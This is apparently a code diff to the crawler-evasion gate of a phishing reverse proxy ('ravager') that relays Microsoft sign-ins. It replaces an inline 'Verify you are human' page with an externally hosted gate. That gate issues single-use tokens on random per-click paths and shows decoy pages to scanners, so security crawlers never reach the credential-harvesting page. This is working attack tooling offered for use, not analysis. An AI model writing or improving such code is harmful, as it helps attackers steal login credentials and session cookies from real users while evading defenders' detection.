@@ -1,7 +1,7 @@
-// ── proxy/humangate.go ───────────────────────────────────────────────────
 package proxy
 
 import (
+	"context"
 	"crypto/hmac"
 	"crypto/rand"
 	"crypto/sha256"
@@ -11,24 +11,29 @@ import (
 	"net/http"
 	"strconv"
 	"strings"
+	"sync"
 	"time"
 
 	evintls "ravager/tls"
 )
 
-// The human gate stands in front of the proxy. A first-time visitor gets a
-// small self-contained page that asks for a click and a light proof-of-work
-// before the phishlet is proxied at all. Crawlers that fetch a link and never
-// run JavaScript (or run it without a real browser) never reach the landing
-// page, so they never collect Microsoft's pre-auth cookies and never show up
-// as an identity-less "visitor" in the dashboard.
+// The human gate lives on a separate host (a static page the operator hosts
+// anywhere). It asks for a click and a light proof-of-work, then posts the
+// answer to /__hc on the phish host. The proxy verifies it, mints a one-time
+// token bound to a fresh random path, and the gate redirects the visitor to
+// that path. The phish host accepts the path only with the token, so a crawler
+// that never ran the gate never reaches the landing page.
 const (
 	cookieHuman     = "ravager_hc"
 	humanPath       = "/__hc"
 	humanTTL        = 12 * time.Hour
 	humanZeros      = 3
 	humanMaxCounter = 5_000_000
+	gateTokenTTL    = 120 * time.Second
 )
+
+// gateOKCtxKey marks a request that arrived with a valid one-time gate token.
+const gateOKCtxKey ctxKey = "ravager_gate_ok"
 
 // humanSecret signs the challenge nonce and the clearance cookie. It is
 // per-process: a restart invalidates old clearances and the visitor simply
@@ -123,34 +128,125 @@ func humanProofOK(nonce string, counter uint64) bool {
 	return hex.EncodeToString(sum[:])[:humanZeros] == strings.Repeat("0", humanZeros)
 }
 
-// humanProof is the JSON the challenge page posts back.
+// humanProof is the JSON the gate page posts back.
 type humanProof struct {
+	Lure    string      `json:"l"`
 	Nonce   string      `json:"n"`
 	Counter uint64      `json:"c"`
 	Browser bgTelemetry `json:"t"`
 }
 
-// handleHumanGate serves the challenge page or the proof endpoint, and returns
-// true when it handled the request. Anything that has not passed the gate is
-// never proxied: document loads get the challenge, everything else gets 404.
-func (e *Engine) handleHumanGate(w http.ResponseWriter, r *http.Request) bool {
-	if r.URL.Path == humanPath {
-		e.serveHumanProof(w, r)
-		return true
-	}
-	if e.humanPassed(r) {
-		return false
-	}
-	if r.Method == http.MethodGet && isDocumentNav(r) {
-		e.serveHumanChallenge(w, r)
-		return true
-	}
-	http.NotFound(w, r)
-	return true
+// gateToken is one verified click: the lure it opens, the fresh path the
+// visitor was sent to, and the moment it stops working. A token is single-use.
+type gateToken struct {
+	Lure string
+	Path string
+	Exp  time.Time
+	Used bool
 }
 
-// serveHumanProof verifies the click proof and issues the clearance cookie.
-func (e *Engine) serveHumanProof(w http.ResponseWriter, r *http.Request) {
+var (
+	gateMu     sync.Mutex
+	gateTokens = map[string]*gateToken{}
+)
+
+func pruneGateTokensLocked(now time.Time) {
+	for k, t := range gateTokens {
+		if t == nil || now.After(t.Exp) || t.Used {
+			delete(gateTokens, k)
+		}
+	}
+}
+
+// mintGateToken creates a one-time token and a fresh random path for it. The
+// path changes per click, so a shared email link never exposes the same entry
+// path to every recipient.
+func mintGateToken(lureID string) (token, path string) {
+	tb := make([]byte, 16)
+	rand.Read(tb)
+	pb := make([]byte, 8)
+	rand.Read(pb)
+	token = hex.EncodeToString(tb)
+	path = "/" + hex.EncodeToString(pb)
+	now := time.Now()
+	gateMu.Lock()
+	pruneGateTokensLocked(now)
+	gateTokens[token] = &gateToken{Lure: lureID, Path: path, Exp: now.Add(gateTokenTTL)}
+	gateMu.Unlock()
+	return token, path
+}
+
+// consumeGateToken validates a token against the path it was minted for and
+// burns it. Returns the lure id on success.
+func consumeGateToken(token, path string) string {
+	if token == "" {
+		return ""
+	}
+	now := time.Now()
+	gateMu.Lock()
+	defer gateMu.Unlock()
+	t, ok := gateTokens[token]
+	if !ok || t == nil || t.Used || now.After(t.Exp) || t.Path != path {
+		return ""
+	}
+	t.Used = true
+	return t.Lure
+}
+
+func gateCORS(w http.ResponseWriter, r *http.Request) {
+	origin := r.Header.Get("Origin")
+	if origin == "" {
+		origin = "*"
+	}
+	w.Header().Set("Access-Control-Allow-Origin", origin)
+	w.Header().Set("Vary", "Origin")
+	w.Header().Set("Access-Control-Allow-Methods", "GET, POST, OPTIONS")
+	w.Header().Set("Access-Control-Allow-Headers", "Content-Type")
+	w.Header().Set("Access-Control-Max-Age", "600")
+}
+
+// handleGateToken runs before botguard so a verified visitor is rescued from
+// any earlier block. It serves /__hc (the gate page's endpoint), validates a
+// _hc token on a lure request, and returns true when it has written a response.
+func (e *Engine) handleGateToken(w http.ResponseWriter, r *http.Request) bool {
+	if r.URL.Path == humanPath {
+		e.serveGateEndpoint(w, r)
+		return true
+	}
+	if r.URL.Query().Get("_hc") == "" {
+		return false
+	}
+	token := r.URL.Query().Get("_hc")
+	lureID := consumeGateToken(token, r.URL.Path)
+	if lureID == "" {
+		e.serveSpoof(w, r)
+		return true
+	}
+	fp := evintls.FingerprintFor(r.RemoteAddr)
+	botguard.rescueHuman(fp)
+	e.setHumanCookie(w)
+	q := r.URL.Query()
+	q.Del("_hc")
+	r.URL.RawQuery = q.Encode()
+	r.URL.Path = "/"
+	r.URL.RawPath = ""
+	*r = *r.WithContext(context.WithValue(r.Context(), gateOKCtxKey, true))
+	return false
+}
+
+// serveGateEndpoint answers the gate page: GET hands out a signed nonce, POST
+// verifies the proof and returns the one-time token plus the redirect URL.
+func (e *Engine) serveGateEndpoint(w http.ResponseWriter, r *http.Request) {
+	gateCORS(w, r)
+	if r.Method == http.MethodOptions {
+		w.WriteHeader(http.StatusNoContent)
+		return
+	}
+	if r.Method == http.MethodGet {
+		w.Header().Set("Content-Type", "application/json")
+		json.NewEncoder(w).Encode(map[string]any{"n": humanNonce(), "d": humanZeros})
+		return
+	}
 	if r.Method != http.MethodPost {
 		http.Error(w, "method not allowed", http.StatusMethodNotAllowed)
 		return
@@ -169,6 +265,11 @@ func (e *Engine) serveHumanProof(w http.ResponseWriter, r *http.Request) {
 		http.Error(w, "verification failed", http.StatusForbidden)
 		return
 	}
+	lure := e.lures.Get(p.Lure)
+	if lure == nil || !lure.Active(time.Now()) {
+		http.Error(w, "unknown lure", http.StatusNotFound)
+		return
+	}
 	fp := evintls.FingerprintFor(r.RemoteAddr)
 	if telemetryIsBot(p.Browser) {
 		botguard.observe(fp, clientIP(r), r.UserAgent(), "human-check", true)
@@ -176,88 +277,32 @@ func (e *Engine) serveHumanProof(w http.ResponseWriter, r *http.Request) {
 		return
 	}
 	botguard.markHuman(fp)
-	e.setHumanCookie(w)
-	w.WriteHeader(http.StatusNoContent)
+	token, path := mintGateToken(lure.ID)
+	host := stripPort(r.Host)
+	w.Header().Set("Content-Type", "application/json")
+	json.NewEncoder(w).Encode(map[string]any{
+		"token": token,
+		"url":   "https://" + host + path + "?_hc=" + token,
+	})
 }
 
-// serveHumanChallenge writes the self-contained verification page. It has no
-// external assets: the only request a crawler gets back is this HTML.
-func (e *Engine) serveHumanChallenge(w http.ResponseWriter, r *http.Request) {
-	nonce := humanNonce()
-	w.Header().Set("Content-Type", "text/html; charset=utf-8")
-	w.Header().Set("Cache-Control", "no-store")
-	w.Header().Set("X-Robots-Tag", "noindex, nofollow")
-	w.WriteHeader(http.StatusOK)
-	io.WriteString(w, humanChallengePage(nonce))
+// handleHumanGate blocks a gated lure path that arrives without a token. A
+// lure with no gate keeps its plain path link, so old links still work.
+func (e *Engine) handleHumanGate(w http.ResponseWriter, r *http.Request) bool {
+	if e.humanPassed(r) || gateOK(r) {
+		return false
+	}
+	if e.lures != nil {
+		if l := e.lures.Match(e.phishlet, r.URL.Path); l != nil && l.Gate != "" {
+			e.serveSpoof(w, r)
+			return true
+		}
+	}
+	return false
 }
 
-// humanChallengePage builds the verification page for one signed nonce.
-func humanChallengePage(nonce string) string {
-	return `<!doctype html>
-<html lang="en"><head><meta charset="utf-8">
-<meta name="viewport" content="width=device-width,initial-scale=1">
-<meta name="robots" content="noindex,nofollow">
-<title>Security check</title>
-<style>
-  :root{color-scheme:dark}
-  *{box-sizing:border-box}
-  body{margin:0;min-height:100vh;display:flex;align-items:center;justify-content:center;
-    background:#0b0b10;color:#e5e7eb;font:14px/1.5 -apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,sans-serif}
-  .card{width:100%;max-width:400px;margin:24px;padding:32px 28px;border-radius:16px;
-    background:#13131a;border:1px solid #262633;box-shadow:0 24px 80px rgba(0,0,0,.55);text-align:center}
-  .mark{width:52px;height:52px;margin:0 auto 20px;border-radius:14px;display:flex;align-items:center;
-    justify-content:center;background:#1b1b25;border:1px solid #2c2c3a}
-  h1{font-size:17px;margin:0 0 8px;font-weight:650}
-  p{margin:0 0 24px;color:#9ca3af;font-size:12.5px}
-  button{width:100%;height:46px;border:0;border-radius:10px;background:#e11d33;color:#fff;
-    font-size:13.5px;font-weight:700;letter-spacing:.02em;cursor:pointer;transition:background .15s}
-  button:hover{background:#c4172b}
-  button:disabled{opacity:.6;cursor:default}
-  .spin{display:inline-block;width:14px;height:14px;margin-right:8px;vertical-align:-2px;
-    border:2px solid rgba(255,255,255,.35);border-top-color:#fff;border-radius:50%;
-    animation:sp .7s linear infinite}
-  @keyframes sp{to{transform:rotate(360deg)}}
-  .err{display:none;margin-top:14px;color:#fca5a5;font-size:12px}
-  .foot{margin-top:22px;color:#4b5563;font-size:11px}
-</style></head><body>
-<div class="card">
-  <div class="mark"><svg width="24" height="24" viewBox="0 0 24 24" fill="none"
-    stroke="#e5e7eb" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round">
-    <path d="M12 2 4 5.5v6.2c0 5.2 3.4 10 8 11.3 4.6-1.3 8-6.1 8-11.3V5.5L12 2Z"/>
-    <path d="m9 12 2 2 4-4"/></svg></div>
-  <h1>Verify you are human</h1>
-  <p>This one-time check keeps automated traffic away from this page.</p>
-  <button id="go" type="button">I am human — continue</button>
-  <div class="err" id="err">The check did not finish. Reload the page and try again.</div>
-  <div class="foot">Protected by a lightweight browser check.</div>
-</div>
-<script>
-(function(){
-  var N=` + "`" + nonce + "`" + `,D=` + strconv.Itoa(humanZeros) + `;
-  var go=document.getElementById('go'),err=document.getElementById('err');
-  function hex(b){var s='';for(var i=0;i<b.length;i++){s+=('0'+b[i].toString(16)).slice(-2);}return s;}
-  async function solve(){
-    var t={w:navigator.webdriver===true,p:navigator.plugins?navigator.plugins.length:0,
-      l:navigator.languages?navigator.languages.length:0,c:!!window.chrome,
-      t:navigator.maxTouchPoints||0,s:screen.width+'x'+screen.height,
-      tz:(Intl.DateTimeFormat().resolvedOptions().timeZone||'')};
-    var enc=new TextEncoder(),c=0,zero='00000000'.slice(0,D);
-    while(true){
-      var d=await crypto.subtle.digest('SHA-256',enc.encode(N+':'+c));
-      if(hex(new Uint8Array(d)).slice(0,D)===zero)break;
-      c++;
-    }
-    var res=await fetch('` + humanPath + `',{method:'POST',headers:{'Content-Type':'application/json'},
-      body:JSON.stringify({n:N,c:c,t:t})});
-    if(!res.ok)throw new Error('rejected');
-    location.reload();
-  }
-  go.addEventListener('click',function(){
-    go.disabled=true;go.innerHTML='<span class="spin"></span>Verifying…';
-    solve().catch(function(){go.disabled=false;go.textContent='I am human — continue';
-      err.style.display='block';});
-  });
-})();
-</script>
-</body></html>`
+// gateOK reports whether the request carried a valid one-time gate token.
+func gateOK(r *http.Request) bool {
+	v, _ := r.Context().Value(gateOKCtxKey).(bool)
+	return v
 }
